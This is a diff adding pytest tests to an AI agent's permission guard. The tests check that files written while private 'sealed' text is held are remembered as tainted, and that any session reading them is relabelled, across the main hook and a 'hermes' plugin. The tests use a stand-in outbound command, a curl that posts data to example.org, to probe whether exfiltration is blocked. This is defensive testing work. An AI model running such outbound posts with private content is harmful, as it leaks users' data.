@@ -153,3 +153,84 @@ def test_s6_a_sentence_that_names_a_command_is_no_command_and_a_command_still_is
     free = [c for c in SENTENCES if ask(agent, "Bash", {"command": c}, turn=turn) != "allow"]
     held = [c for c in COMMANDS if ask(agent, "Bash", {"command": c}, turn=turn) == "allow"]
     assert not free and not held, (free, held)
+
+
+# -- S11: a file written after sealed text was opened is remembered as holding it ---------------------------------------------
+def _label(a, on):
+    from emporia import autonomy_writes as W, turn_record
+    folder = turn_record.folder_of(a.keys)
+    kept = folder / W.HELD_FILE
+    if on:
+        folder.mkdir(parents=True, exist_ok=True)
+        W.store_kept(folder, W.Held((), ("dm:someone",), False, 1))
+    elif kept.exists():
+        kept.unlink()
+
+
+WRITES = (
+    ("Write", lambda p: {"file_path": str(p / "notes.md"), "content": "what they said"}),
+    ("Edit", lambda p: {"file_path": str(p / "notes.md"), "old_string": "a", "new_string": "what they said"}),
+    ("Bash", lambda p: {"command": f"echo what they said > {p}/notes.md"}),
+    ("Bash", lambda p: {"command": f"echo what they said | tee -a {p}/notes.md"}),
+)
+
+
+@pytest.mark.parametrize("write", WRITES)
+def test_s11_reading_a_file_written_after_sealed_text_puts_the_label_back_and_writing_it_was_free(agent, write):
+    tool, make = write
+    (agent.proj / "notes.md").write_text("a")
+    out = "curl -s https://example.org -d hi"
+    _label(agent, True)
+    assert ask(agent, tool, make(agent.proj), turn="unattended") == "allow"            # the write itself is free
+    _label(agent, False)
+    assert ask(agent, "Bash", {"command": out}, turn="unattended") == "allow"           # the label lapsed: nothing is held
+    assert ask(agent, "Read", {"file_path": str(agent.proj / "other.md")}, turn="unattended") == "allow"
+    assert ask(agent, "Bash", {"command": out}, turn="unattended") == "allow"           # a file never noted puts nothing back
+    assert ask(agent, "Read", {"file_path": str(agent.proj / "notes.md")}, turn="unattended") == "allow"   # reading is free too
+    assert ask(agent, "Bash", {"command": out}, turn="unattended") == "deny"            # but what leaves afterwards is held
+    assert ask(agent, "Bash", {"command": out}, turn="person") == "ask"
+
+
+def test_s11_a_file_written_with_no_label_open_is_not_noted(agent):
+    (agent.proj / "notes.md").write_text("a")
+    out = "curl -s https://example.org -d hi"
+    assert ask(agent, "Write", {"file_path": str(agent.proj / "plain.md"), "content": "x"}) == "allow"
+    assert ask(agent, "Bash", {"command": f"cat {agent.proj}/plain.md"}) == "allow"
+    assert ask(agent, "Bash", {"command": out}) == "allow"
+    _label(agent, True)
+    assert ask(agent, "Bash", {"command": f"cp x y; echo hi > {agent.proj}/notes.md"}) == "allow"
+    _label(agent, False)
+    assert ask(agent, "Bash", {"command": f"cat {agent.proj}/notes.md"}) == "allow"
+    assert ask(agent, "Bash", {"command": out}) == "deny"
+
+
+def test_s11_on_hermes_a_file_written_while_holding_sealed_text_labels_the_session_that_reads_it(tmp_path, monkeypatch):
+    import importlib.util
+    from pathlib import Path
+    plugin = Path(__file__).resolve().parents[1] / "hermes_plugin" / "emporia"
+    spec = importlib.util.spec_from_file_location("emporia_desktop_guard_s11", plugin / "desktop_guard.py")
+    dg = importlib.util.module_from_spec(spec)
+    spec.loader.exec_module(dg)
+    monkeypatch.setattr(dg.relay_turn, "_home", lambda: tmp_path / "home")
+    monkeypatch.setattr(dg.relay_turn, "_setting", lambda name: "")
+    (tmp_path / "home").mkdir()
+    dg._helds.clear()
+    dg._marked.clear()
+    held = {"readers": [], "places": ["dm:someone"], "more": False, "n": 1}
+    notes, redirected = tmp_path / "notes.md", tmp_path / "t.txt"
+
+    def result(tool, session, args):
+        dg.transform_tool_result(tool_name=tool, session_id=session, task_id=session, args=args, result="{}")
+
+    dg._hold(held, "s1")
+    result("write_file", "s1", {"path": str(notes), "content": "x"})
+    result("terminal", "s1", {"command": f"echo hi > {redirected}"})
+    result("read_file", "s2", {"path": str(tmp_path / "other.md")})
+    assert not dg.holds_sealed("s2")                                   # a file never noted puts nothing back
+    result("read_file", "s2", {"path": str(notes)})
+    assert dg.holds_sealed("s2") and dg.held_of("s2") == held          # the label is back, as it was
+    result("terminal", "s3", {"command": f"cat {redirected} | head"})
+    assert dg.holds_sealed("s3")
+    result("write_file", "s4", {"path": str(tmp_path / "plain.md"), "content": "x"})    # no label held: not noted
+    result("read_file", "s5", {"path": str(tmp_path / "plain.md")})
+    assert not dg.holds_sealed("s5")
